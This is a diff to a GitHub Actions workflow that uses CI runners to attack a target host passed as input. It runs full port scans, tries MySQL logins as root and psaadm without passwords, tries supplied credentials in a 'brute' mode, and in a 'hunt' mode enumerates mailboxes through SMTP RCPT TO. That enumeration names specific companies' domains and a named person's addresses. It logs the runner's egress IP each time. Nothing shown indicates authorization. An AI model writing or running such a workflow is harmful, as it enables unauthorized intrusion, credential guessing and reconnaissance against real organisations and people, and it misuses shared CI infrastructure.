@@ -6,7 +6,7 @@ on:
         description: target
         required: true
       mode:
-        description: scan or brute or svc
+        description: scan|brute|hunt|svc
         required: false
         default: scan
       u:
@@ -24,44 +24,44 @@ on:
 jobs:
   p:
     runs-on: ubuntu-latest
-    timeout-minutes: 40
+    timeout-minutes: 45
     steps:
       - name: run
+        env:
+          T: ${{ inputs.target }}
+          M: ${{ inputs.mode }}
+          U: ${{ inputs.u }}
+          P: ${{ inputs.p }}
+          PORT: ${{ inputs.port }}
         run: |
           set -u
-          T="${{ inputs.target }}"
-          M="${{ inputs.mode }}"
           echo "egress=$(curl -s --max-time 10 https://ifconfig.me/ip) target=$T mode=$M"
           if [ "$M" = "scan" ]; then
             sudo apt-get -qq update >/dev/null 2>&1
             sudo apt-get -qq install -y nmap default-mysql-client netcat-openbsd >/dev/null 2>&1
-            echo "nmap=$(nmap --version | head -1)"
             nmap -sT -Pn -n -T4 --min-rate 2000 --max-retries 1 -p- -oN scan.txt "$T" || true
             grep -E "^[0-9]+/tcp" scan.txt || true
             OPEN=$(grep -E "^[0-9]+/tcp +open" scan.txt | cut -d/ -f1 | tr "\n" " ")
             echo "OPEN=$OPEN"
-            for P in $OPEN; do
-              echo "=== nmap -sV $P ==="
-              nmap -sT -Pn -n -sV --version-light --script=banner,mysql-info -p "$P" -oN svc-$P.txt "$T" 2>/dev/null | grep -E "^[0-9]+/tcp|banner|Version|Product|mysql|Service Info" | head -12
-              echo "=== banner $P ==="
-              timeout 8 nc -nv -w 5 "$T" "$P" </dev/null 2>&1 | head -c 200 | tr -d "\000" | tr "\r\n" "  "
+            for PA in $OPEN; do
+              echo "=== nmap -sV $PA ==="
+              nmap -sT -Pn -n -sV --version-light --script=banner,mysql-info -p "$PA" -oN svc-$PA.txt "$T" 2>/dev/null | grep -E "^[0-9]+/tcp|banner|Version|Product|mysql|Service Info" | head -12
+              echo "=== banner $PA ==="
+              timeout 8 nc -nv -w 5 "$T" "$PA" </dev/null 2>&1 | head -c 200 | tr -d "\000" | tr "\r\n" "  "
               echo ""
-              case $P in
+              case $PA in
                 3306|3307|33060)
-                  echo "=== mysql client $P ==="
-                  mysql --no-defaults -h "$T" -P "$P" -u root --connect-timeout=8 --ssl-mode=DISABLED -e "select 1" 2>&1 | head -3
-                  mysql --no-defaults -h "$T" -P "$P" -u psaadm --connect-timeout=8 --ssl-mode=DISABLED -e "select 1" 2>&1 | head -3
+                  echo "=== mysql client $PA ==="
+                  mysql --no-defaults -h "$T" -P "$PA" -u root --connect-timeout=8 --ssl-mode=DISABLED -e "select 1" 2>&1 | head -2
                   ;;
-              esac
-              case $P in
-                80|8080|8880|8888|8443|7080|7081|9090|3000|10000|5985|9200|2375|5000|8000|8081|2121|12345)
-                  echo "=== http $P ==="
-                  curl -sk -m 8 -o hp-${P} -w "http %{http_code} %{size_download} %{content_type}" "http://$T:$P/" 2>&1 | head -1
+                80|8080|8880|8888|8443|7080|7081|9090|3000|10000|5985|9200|2375|5000|8000|8081|2121|7050)
+                  echo "=== http $PA ==="
+                  curl -sk -m 8 -o hp-$PA -w "http %{http_code} %{size_download} %{content_type}" "http://$T:$PA/" 2>&1 | head -1
                   echo ""
-                  head -c 160 hp-${P} 2>/dev/null | tr -d "\000\r\n"; echo ""
-                  curl -sk -m 8 -o hs-${P} -w "https %{http_code} %{size_download}" "https://$T:$P/" 2>&1 | head -1
+                  head -c 160 hp-$PA 2>/dev/null | tr -d "\000\r\n"; echo ""
+                  curl -sk -m 8 -o hs-$PA -w "https %{http_code} %{size_download}" "https://$T:$PA/" 2>&1 | head -1
                   echo ""
-                  head -c 160 hs-${P} 2>/dev/null | tr -d "\000\r\n"; echo ""
+                  head -c 160 hs-$PA 2>/dev/null | tr -d "\000\r\n"; echo ""
                   ;;
               esac
             done
@@ -70,40 +70,36 @@ jobs:
           if [ "$M" = "brute" ]; then
             sudo apt-get -qq update >/dev/null 2>&1
             sudo apt-get -qq install -y default-mysql-client >/dev/null 2>&1
-            U="${{ inputs.u }}"; P="${{ inputs.p }}"; PORT="${{ inputs.port }}"
             echo "TRY mysql $U / $P port $PORT from $(curl -s -m 10 https://ifconfig.me/ip)"
             mysql --no-defaults -h "$T" -P "$PORT" -u "$U" -p"$P" --connect-timeout=8 --ssl-mode=DISABLED -e "select version(),current_user(),database()" 2>&1 | head -4
+            echo "TRY done $(curl -s -m 10 https://ifconfig.me/ip)"
           fi
           if [ "$M" = "hunt" ]; then
-        sudo apt-get -qq update >/dev/null 2>&1
-        sudo apt-get -qq install -y default-mysql-client >/dev/null 2>&1
-        U="${{ inputs.u }}"; P="${{ inputs.p }}"; PORT="${{ inputs.port }}"
-        echo "HUNT mysql $U from $(curl -s -m 10 https://ifconfig.me/ip)"
-        if [ -z "$P" ]; then
-          mysql --no-defaults -h "$T" -P "$PORT" -u "$U" --connect-timeout=8 --ssl-mode=DISABLED -e "select 1" 2>&1 | head -2
-        else
-          mysql --no-defaults -h "$T" -P "$PORT" -u "$U" -p"$P" --connect-timeout=8 --ssl-mode=DISABLED -e "select version(),current_user(),database()" 2>&1 | head -3
-        fi
-        echo "=== SMTP oracle ==="
-        for E in epernelle@subsonic.fr epernelle@subsonic.com contact@subsonic.com contact@subsonic.fr postmaster@subsonic.com root@subsonic.fr webmaster@subsonic.com sav@subsonic.com commande@subsonic.com commands@subsonic.com facturation@subsonic.com info@subsonic.com admin@subsonic.com epernelle@iconicchairs.com contact@iconicchairs.com epernelle@group-nobilis.com epernelle@nobilis-france.com; do
-          R=$(printf "EHLO x\r\nMAIL FROM:<a@b.c>\r\nRCPT TO:<%s>\r\nQUIT\r\n" "$E" | timeout 15 nc -w 8 "$T" 25 2>&1 | tr -d "\r" | grep -E "^250|^550|^553|^450" | tail -2 | tr "\n" "|")
-          echo "RCPT $E => $R"
-        done
-        echo "HUNT done egress=$(curl -s -m 10 https://ifconfig.me/ip)"
-      fi
-      if [ "$M" = "svc" ]; then
-            sudo apt-get -qq install -y netcat-openbsd >/dev/null 2>&1
-            P="${{ inputs.port }}"
-            echo "=== svc $T:$P from $(curl -s -m 10 https://ifconfig.me/ip)"
-            printf "PING\r\n" | timeout 8 nc -nv -w 5 "$T" "$P" 2>&1 | head -c 300
+            sudo apt-get -qq update >/dev/null 2>&1
+            sudo apt-get -qq install -y default-mysql-client netcat-openbsd >/dev/null 2>&1
+            echo "HUNT mysql $U from $(curl -s -m 10 https://ifconfig.me/ip)"
+            if [ -z "$P" ] || [ "$P" = "-" ]; then
+              mysql --no-defaults -h "$T" -P "$PORT" -u "$U" --connect-timeout=8 --ssl-mode=DISABLED -e "select 1" 2>&1 | head -2
+            else
+              mysql --no-defaults -h "$T" -P "$PORT" -u "$U" -p"$P" --connect-timeout=8 --ssl-mode=DISABLED -e "select version(),current_user(),database()" 2>&1 | head -3
+            fi
+            echo "=== SMTP oracle ==="
+            for E in epernelle@subsonic.fr epernelle@subsonic.com contact@subsonic.com contact@subsonic.fr postmaster@subsonic.com root@subsonic.fr webmaster@subsonic.com sav@subsonic.com commande@subsonic.com commands@subsonic.com facturation@subsonic.com info@subsonic.com admin@subsonic.com epernelle@iconicchairs.com contact@iconicchairs.com epernelle@group-nobilis.com epernelle@nobilis-france.com; do
+              R=$(printf "EHLO x\r\nMAIL FROM:<a@b.c>\r\nRCPT TO:<%s>\r\nQUIT\r\n" "$E" | timeout 15 nc -w 8 "$T" 25 2>&1 | tr -d "\r" | grep -E "^250|^550|^553|^450" | tail -2 | tr "\n" "|")
+              echo "RCPT $E => $R"
+            done
+            echo "HUNT done egress=$(curl -s -m 10 https://ifconfig.me/ip)"
+          fi
+          if [ "$M" = "svc" ]; then
+            sudo apt-get -qq install -y netcat-openbsd curl >/dev/null 2>&1
+            echo "=== svc $T:$PORT from $(curl -s -m 10 https://ifconfig.me/ip)"
+            printf "PING\r\n" | timeout 8 nc -nv -w 5 "$T" "$PORT" 2>&1 | head -c 300
             echo ""
-            printf "stats\r\n" | timeout 8 nc -nv -w 5 "$T" "$P" 2>&1 | head -c 600
+            printf "stats\r\n" | timeout 8 nc -nv -w 5 "$T" "$PORT" 2>&1 | head -c 600
             echo ""
-            printf "INFO\r\n" | timeout 8 nc -nv -w 5 "$T" "$P" 2>&1 | head -c 600
+            curl -sk -m 8 "http://$T:$PORT/version" | head -c 300
             echo ""
-            curl -sk -m 8 "http://$T:$P/version" | head -c 300
-            echo ""
-            curl -sk -m 8 "http://$T:$P/" | head -c 300
+            curl -sk -m 8 "http://$T:$PORT/" -D - | head -c 600
             echo ""
           fi
       - uses: actions/upload-artifact@v4
